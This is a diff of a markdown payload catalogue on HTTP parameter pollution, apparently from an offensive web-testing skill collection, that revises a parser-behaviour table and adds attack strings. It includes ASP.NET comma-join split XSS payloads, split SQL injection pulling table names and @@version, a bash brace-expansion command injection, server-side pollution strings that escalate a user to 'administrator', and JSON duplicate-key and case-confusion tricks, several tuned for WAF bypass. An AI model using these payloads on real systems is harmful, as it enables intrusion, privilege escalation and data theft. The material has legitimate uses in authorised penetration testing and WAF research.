@@ -16,20 +16,22 @@ Exhaustive per-stack pollution payloads and split-injection catalogue. **Authori
 | Node Express (`qs`) | `['a','b']` (array) | — | array/type confusion |
 | Go `net/http` `r.FormValue` | `a` (first) | `r.Form[...]` | first-wins mismatch |
 | Ruby Rails / Rack | `b` (last) | — | `;` cloaking, `p[]` array |
-| Perl CGI / mod_perl | varies | — | verify |
+| Perl CGI / Apache, mod_perl (libapreq2) | `a` (first, per Carettoni/Di Paola 2009) | `param()` in list context | first-wins mismatch |
+| Python / Zope | `['a','b']` (list, 2009 table) | — | type confusion |
 
-## 2. ASP.NET comma-join split (the 2025 Ethiack technique)
+## 2. ASP.NET comma-join split (Ethiack, 2025-08-04)
 
 ```text
 # HttpUtility.ParseQueryString joins dupes with commas; JS treats commas as expression separators.
 # Each fragment alone looks benign; ASP.NET rebuilds the signature the WAF never saw whole.
 ?q=1'&q=alert(document.domain)&q='2            -> reflected JS string: 1',alert(document.domain),'2
-?q=<svg&q=onload=alert(1)&q=>                   -> tag split across params
-?name=<img src=x&name=onerror=alert(1)>         -> attribute split
-# Reporting figure: basic injection ~17.6% WAF bypass -> ~70.6% with pollution splitting.
+?q=<svg x='&q='onload=alert(1)>                 -> <svg x=','onload=alert(1)>  (comma inside the quoted value)
+?name=<img src=x&name=%20onerror=alert(1)>      -> <img src=x, onerror=alert(1)>  (space starts a new attribute)
+# Ethiack's measured payloads: q=';alert(1),' passed 17.6% of 17 WAF configs;
+# q=1'%0aasd=window&q=def="al"+"ert"&q=asd[def](1)+' passed 70.6%.
 ```
 
-Only where the stack comma-joins (ASP.NET / classic ASP) **and** the sink reassembles into one executable value. Inert on array-based stacks.
+Only where duplicates become `a,b` (ASP.NET, classic ASP, Node sinks that stringify `req.query` arrays) **and** the sink reassembles into one executable value. Inert where the sink keeps an array.
 
 ## 3. JSON pollution
 
@@ -47,7 +49,7 @@ Only where the stack comma-joins (ASP.NET / classic ASP) **and** the sink reasse
 
 // nested-structure / whitespace tricks to confuse the WAF's JSON model (WAFFLED)
 {"a":   "clean"  ,"a":"<payload>"}
-{"a":"clean"}​{"a":"<payload>"}          // trailing garbage / dual objects some parsers accept
+{"a":"clean"} {"a":"<payload>"}          // two objects separated by a space: Go json.Decoder reads the first and accepts trailing data; Python json.loads rejects
 ```
 
 ## 4. Query-vs-body and location override
@@ -103,18 +105,56 @@ Extra leading '&':          /path?&malicious=payload
 
 Pairs with `godmode-web-cache-poisoning` (slip an unkeyed param into a cached response).
 
-## 7. Split other injections across duplicates
+## 7. Split other injections across duplicates (ASP.NET comma-join)
+
+Each line shows the fragments and the exact string the comma-join produces. The comma has to land somewhere the
+target grammar ignores or accepts: inside a comment, inside a quoted value, as an SQL list separator, as a JS
+comma operator, or inside bash brace expansion.
 
 ```text
-# Split SQLi (sink concatenates comma-joined value):
-?id=1&id=UNION&id=SELECT&id=password&id=FROM&id=users     (ASP.NET comma-join -> "1,UNION,SELECT,...")
-# Split XSS:
-?x=<script&x=>alert(1)<&x=/script>
-# Split command (where a sink joins):
-?cmd=cat&cmd=/etc/passwd
+# SQLi, commas become column separators (MSSQL behind ASP.NET; the Carettoni/Di Paola 2009 example shape):
+?id=1 UNION SELECT 1&id=2&id=name FROM sys.tables--     -> 1 UNION SELECT 1,2,name FROM sys.tables--
+# SQLi, commas swallowed by comments so every keyword sits in its own parameter:
+?id=1/*&id=*/UNION/*&id=*/SELECT/*&id=*/@@version--     -> 1/*,*/UNION/*,*/SELECT/*,*/@@version--
+# XSS in a JS string context (Ethiack-style):
+?q=1'&q=alert(document.domain)&q='2                     -> 1',alert(document.domain),'2
+# XSS in HTML, commas inside a quoted attribute value:
+?q=<svg x='&q='onload=alert(document.domain)>            -> <svg x=','onload=alert(document.domain)>
+# XSS in HTML, comma ends an unquoted value and a space starts the next attribute:
+?name=<img src=x&name=%20onerror=alert(document.domain)> -> <img src=x, onerror=alert(document.domain)>
+# XSS, commas inside JS comments:
+?x=<script>/*&x=*/alert(document.domain)/*&x=*/</script> -> <script>/*,*/alert(document.domain)/*,*/</script>
+# Command injection where the sink runs bash (brace expansion turns the comma into a space):
+?cmd={cat&cmd=/etc/hostname}                            -> {cat,/etc/hostname}   (bash only; inert in sh/dash)
 ```
 
-Confirm the sink reassembles the fragments into one parsable/executable value — otherwise splitting is inert.
+Invalid shapes to avoid: `<svg,onload=...>` (the comma becomes part of the tag name), `<img src=x,onerror=...>`
+(the comma stays inside the unquoted `src` value), `1,UNION,SELECT,...` (not valid SQL).
+Confirm the sink reassembles the fragments into one parsable value, otherwise splitting is inert.
+
+## 7b. Server-side parameter pollution (PortSwigger Academy SSPP)
+
+```text
+name=peter%23foo                 # truncate server-appended params
+name=peter%26foo=xyz             # inject unknown param (no change = injected, ignored)
+name=peter%26email=foo           # inject a real internal param
+name=peter%26name=administrator  # override; read which copy the internal stack keeps
+name=peter%2f..%2fadmin          # REST path traversal in the internal URL
+name=peter","access_level":"administrator            # string -> internal JSON
+{"name":"peter\",\"access_level\":\"administrator"}  # JSON value -> internal JSON
+```
+
+## 7c. JSON interoperability set (Bishop Fox; Trail of Bits 2025-06-17)
+
+```json
+{"id":1,"qty":-1,"qty":1}
+{"role":"user","ROLE":"admin"}
+{"test":1,"test\ud800":2}
+{"test":1,"extra":"a"/*,"test":2*/}
+{"test":1.0e4096}
+{"-":true}
+```
+Go `encoding/json`: last duplicate wins, keys match case-insensitively, `json:"-,"` binds the key literally named `-`.
 
 ## 8. Auth/logic override targets
 
